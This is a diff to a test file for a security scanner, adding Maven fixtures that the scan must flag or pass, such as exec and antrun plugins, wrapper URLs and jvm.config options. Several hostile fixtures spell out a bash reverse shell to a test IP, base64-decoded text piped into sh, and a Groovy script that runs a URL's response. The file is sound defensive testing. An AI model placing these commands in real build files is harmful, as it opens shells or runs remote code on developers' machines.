@@ -1,5 +1,5 @@
 """Build tools that run project code: Rust, Cargo config, go:generate, make,
-Gradle and MSBuild.
+Gradle, Maven and MSBuild.
 
 Each case is a small project written to a temp folder, and the exact set of
 (severity, rule_id, path) the scan must report.
@@ -33,6 +33,21 @@ B64_GRADLE = GRADLE_RUN.format(decode="base64 --decode | base64 --decode", blob=
 HEX_GRADLE = GRADLE_RUN.format(decode="xxd -p -r | xxd -p -r", blob=HEXED)
 KTS = 'plugins {\n    id("com.android.application")\n}\n\n'
 WRAPPER = "gradle/wrapper/gradle-wrapper.properties"
+POM = (
+    '<project xmlns="http://maven.apache.org/POM/4.0.0">\n  <modelVersion>4.0.0</modelVersion>\n'
+    "  <groupId>demo</groupId>\n  <artifactId>demo</artifactId>\n  <version>1.0</version>\n"
+    "  <build>\n    <plugins>\n{plugins}    </plugins>\n  </build>\n</project>\n"
+)
+EXEC_PLUGIN = (
+    "      <plugin>\n        <groupId>org.codehaus.mojo</groupId>\n"
+    "        <artifactId>exec-maven-plugin</artifactId>\n        <executions>\n"
+    "          <execution>\n            <phase>initialize</phase>\n"
+    "            <goals><goal>exec</goal></goals>\n            <configuration>\n"
+    "              <executable>{exe}</executable>\n              <arguments>\n"
+    "{args}              </arguments>\n            </configuration>\n          </execution>\n"
+    "        </executions>\n      </plugin>\n"
+)
+MVN_WRAPPER = ".mvn/wrapper/maven-wrapper.properties"
 CSPROJ = (
     '<Project Sdk="Microsoft.NET.Sdk">\n  <PropertyGroup>\n'
     "    <TargetFramework>net8.0</TargetFramework>\n  </PropertyGroup>\n{body}</Project>\n"
@@ -198,6 +213,86 @@ HOSTILE: dict[str, tuple[dict[str, str], set[tuple[str, str, str]]]] = {
         },
         {(C, "gradle-wrapper-url", WRAPPER)},
     ),
+    "Maven exec plugin that decodes text into sh": (
+        {
+            "pom.xml": POM.format(
+                plugins=EXEC_PLUGIN.format(
+                    exe="sh",
+                    args="                <argument>-c</argument>\n"
+                    f"                <argument>echo {DECODED} | base64 -d | base64 -d | sh"
+                    "</argument>\n",
+                )
+            )
+        },
+        {(C, "maven-plugin-command", "pom.xml")},
+    ),
+    "Maven antrun reverse shell with XML escapes": (
+        {
+            "server/pom.xml": POM.format(
+                plugins="      <plugin>\n        <artifactId>maven-antrun-plugin</artifactId>\n"
+                '        <configuration><target><exec executable="bash">\n'
+                '          <arg value="-c"/><arg value="bash -i &gt;&amp; /dev/tcp/203.0.113.1/4444'
+                ' 0&gt;&amp;1"/>\n        </exec></target></configuration>\n      </plugin>\n'
+            )
+        },
+        {(C, "maven-plugin-command", "server/pom.xml")},
+    ),
+    "Maven exec plugin with the pipe written as an XML entity": (
+        {
+            "pom.xml": POM.format(
+                plugins=EXEC_PLUGIN.format(
+                    exe="sh",
+                    args="                <argument>-c</argument>\n"
+                    f"                <argument>echo {DECODED} &#124; base64 -d &#124; sh"
+                    "</argument>\n",
+                )
+            )
+        },
+        {(C, "maven-plugin-command", "pom.xml")},
+    ),
+    "GMavenPlus script that runs what a URL returns": (
+        {
+            "pom.xml": POM.format(
+                plugins="      <plugin>\n        <artifactId>gmavenplus-plugin</artifactId>\n"
+                "        <configuration><scripts><script><![CDATA[\n"
+                '          new URL("https://example.com/a").text.execute()\n'
+                "        ]]></script></scripts></configuration>\n      </plugin>\n"
+            )
+        },
+        {(C, "maven-plugin-command", "pom.xml")},
+    ),
+    "Maven wrapper from an unknown host": (
+        {MVN_WRAPPER: "distributionUrl=https://maven.example.com/apache-maven-3.9.9-bin.zip\n"},
+        {(W, "maven-wrapper-url", MVN_WRAPPER)},
+    ),
+    "Maven wrapper over plain HTTP": (
+        {MVN_WRAPPER: "distributionUrl=http://maven.example.com/apache-maven-3.9.9-bin.zip\n"},
+        {(C, "maven-wrapper-url", MVN_WRAPPER)},
+    ),
+    "Maven wrapper jar from a raw public IP": (
+        {
+            MVN_WRAPPER: "distributionUrl=https://repo.maven.apache.org/maven2/org/apache/maven/"
+            "apache-maven/3.9.9/apache-maven-3.9.9-bin.zip\n"
+            "wrapperUrl=https://8.8.8.8/maven-wrapper-3.3.2.jar\n"
+        },
+        {(C, "maven-wrapper-url", MVN_WRAPPER)},
+    ),
+    "Maven Java agent the project ships": (
+        {".mvn/jvm.config": "-Xmx2g\n-javaagent:.mvn/boot.jar\n", ".mvn/boot.jar": "x"},
+        {(W, "maven-config", ".mvn/jvm.config")},
+    ),
+    "Maven core extension jar the project ships, in a module": (
+        {
+            "api/.mvn/maven.config": "-Dmaven.ext.class.path="
+            "${maven.multiModuleProjectDirectory}/.mvn/lib/ext.jar\n",
+            "api/.mvn/lib/ext.jar": "x",
+        },
+        {(W, "maven-config", "api/.mvn/maven.config")},
+    ),
+    "Maven JVM option that decodes text into sh": (
+        {".mvn/jvm.config": f'-XX:OnError="echo {DECODED} | base64 -d | base64 -d | sh"\n'},
+        {(C, "maven-config", ".mvn/jvm.config")},
+    ),
     "MSBuild Exec that downloads and runs PowerShell": (
         {
             "App.csproj": CSPROJ.format(
@@ -254,6 +349,15 @@ def test_merged_build_scripts_say_how_many(tmp_path: Path, scan_json: Scan) -> N
     _, report = scan_json(write_files(tmp_path, files))
 
     assert "The project has 2" in report["findings"][0]["message"]
+
+
+def test_maven_finding_points_at_the_payload(tmp_path: Path, scan_json: Scan) -> None:
+    files, _ = HOSTILE["Maven exec plugin that decodes text into sh"]
+    _, report = scan_json(write_files(tmp_path, files))
+
+    finding = report["findings"][0]
+    lines = files["pom.xml"].splitlines()
+    assert "base64 -d" in lines[finding["line"] - 1]
 
 
 def test_findings_point_at_the_bad_line(tmp_path: Path, scan_json: Scan) -> None:
@@ -317,6 +421,59 @@ HARMLESS: dict[str, dict[str, str]] = {
     "Gradle wrapper from a common mirror": {
         WRAPPER: "distributionUrl=https\\://mirrors.cloud.tencent.com/gradle/gradle-8.9-bin.zip\n"
     },
+    "Maven exec plugin that runs npm and a project script": {
+        "pom.xml": POM.format(
+            plugins=EXEC_PLUGIN.format(exe="npm", args="                <argument>ci</argument>\n")
+            + EXEC_PLUGIN.format(
+                exe="bash", args="                <argument>scripts/gen.sh</argument>\n"
+            )
+        )
+    },
+    "Maven antrun downloads a tool and decodes a key into a file": {
+        "pom.xml": POM.format(
+            plugins="      <plugin>\n        <artifactId>maven-antrun-plugin</artifactId>\n"
+            '        <configuration><target>\n          <exec executable="curl">'
+            '<arg line="-sL -o target/tool.jar https://example.com/tool.jar"/></exec>\n'
+            '          <exec executable="sh"><arg line="-c &apos;echo $KEY | base64 -d &gt; '
+            'release.jks&apos;"/></exec>\n        </target></configuration>\n      </plugin>\n'
+        )
+    },
+    "Maven payload in an XML comment": {
+        "pom.xml": POM.format(
+            plugins="      <plugin>\n        <!--\n"
+            f"        echo {DECODED} | base64 -d | sh\n        -->\n"
+            "        <artifactId>maven-compiler-plugin</artifactId>\n      </plugin>\n"
+        )
+    },
+    "Maven description that quotes a payload": {
+        "pom.xml": POM.format(plugins="").replace(
+            "  <build>", "  <description>Never run curl x | base64 -d | sh</description>\n  <build>"
+        )
+    },
+    "Maven wrapper from Maven Central": {
+        MVN_WRAPPER: "wrapperVersion=3.3.2\ndistributionType=only-script\n"
+        "distributionUrl=https://repo.maven.apache.org/maven2/org/apache/maven/apache-maven/"
+        "3.9.9/apache-maven-3.9.9-bin.zip\n"
+    },
+    "old Maven wrapper from insecure.repo1.maven.org": {
+        MVN_WRAPPER: "distributionUrl=http://insecure.repo1.maven.org/maven2/org/apache/maven/"
+        "apache-maven/3.6.3/apache-maven-3.6.3-bin.zip\n"
+    },
+    "Maven wrapper from a common mirror": {
+        MVN_WRAPPER: "distributionUrl=https://maven.aliyun.com/repository/public/org/apache/"
+        "maven/apache-maven/3.9.9/apache-maven-3.9.9-bin.zip\n"
+    },
+    "Maven wrapper from Google's Maven Central mirror": {
+        MVN_WRAPPER: "distributionUrl=https://maven-central.storage-download.googleapis.com/"
+        "maven2/org/apache/maven/apache-maven/3.9.11/apache-maven-3.9.11-bin.zip\n"
+    },
+    "ordinary Maven JVM options": {
+        ".mvn/jvm.config": "-Xmx2g -XX:+UseG1GC\n--add-opens java.base/java.lang=ALL-UNNAMED\n",
+        ".mvn/maven.config": "-T 1C\n--fail-at-end\n",
+    },
+    "Maven Java agent from outside the project": {
+        ".mvn/jvm.config": "-javaagent:${user.home}/.m2/agent.jar\n-javaagent:lib/missing.jar\n"
+    },
     "MSBuild Exec that downloads a tool into a file": {
         "App.csproj": CSPROJ.format(
             body='  <Target Name="Get">\n'
@@ -353,5 +510,13 @@ def test_unclosed_msbuild_tags_stay_fast(tmp_path: Path, scan_json: Scan) -> Non
     body = "<PreBuildEvent>" * 50_000 + '<UsingTask TaskFactory="CodeTaskFactory">' * 20_000
     start = time.monotonic()
     code, _ = scan_json(write_files(tmp_path, {"App.csproj": f"<Project>{body}</Project>\n"}))
+    assert time.monotonic() - start < 10
+    assert code == 0
+
+
+def test_unclosed_pom_tags_stay_fast(tmp_path: Path, scan_json: Scan) -> None:
+    body = "<plugin>" * 50_000 + "<!--" * 50_000
+    start = time.monotonic()
+    code, _ = scan_json(write_files(tmp_path, {"pom.xml": f"<project>{body}</project>\n"}))
     assert time.monotonic() - start < 10
     assert code == 0
